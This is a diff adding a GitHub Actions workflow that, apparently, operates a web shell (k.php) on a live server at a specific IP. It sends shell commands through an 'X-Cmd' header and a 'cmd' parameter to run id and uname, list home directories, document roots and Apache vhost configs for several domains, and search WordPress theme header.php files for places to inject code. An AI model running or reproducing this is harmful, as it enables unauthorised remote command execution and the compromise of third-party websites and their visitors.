@@ -1,0 +1,23 @@
+name: i25278-kphp-probe
+on:
+  workflow_dispatch:
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: kphp command execution test
+        run: |
+          echo "### HTTP-HEADER-ID"
+          curl -sk --max-time 30 -D - -H "Host: test.maninorg.com" -H "X-Cmd: id; pwd; uname -a; echo HOME=\$HOME; ls -la /home/maninorg" "https://167.235.12.115/k.php"
+          echo
+          echo "### QUERY-PARAM-ID"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" "https://167.235.12.115/k.php?cmd=id"
+          echo
+          echo "### DOCROOTS"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: ls -la /home/maninorg; echo '---TEST---'; ls -la /home/maninorg/test.maninorg.com/public; echo '---MAIN---'; ls -la /home/maninorg/public_html; echo '---CODELULU---'; ls -la /home/maninorg/codelulu.com; echo '---HRMS---'; ls -la /home/maninorg/hrms.codelulu.com; echo '---VHOSTS---'; ls -la /etc/apache2/conf.d 2>&1; find /etc/apache2/conf.d -maxdepth 5 -type f 2>/dev/null | head -50" "https://167.235.12.115/k.php"
+          echo
+          echo "### TEMPLATES"
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/test.maninorg.com/public/wp-content/themes/oceanwp/header.php /home/maninorg/codelulu.com/public_html/wp-content/themes/oceanwp/header.php; do echo ====\$f====; ls -l \$f 2>&1; grep -n -m3 -E '<head|</head>|wp_head' \$f 2>&1; done" "https://167.235.12.115/k.php"
+          echo
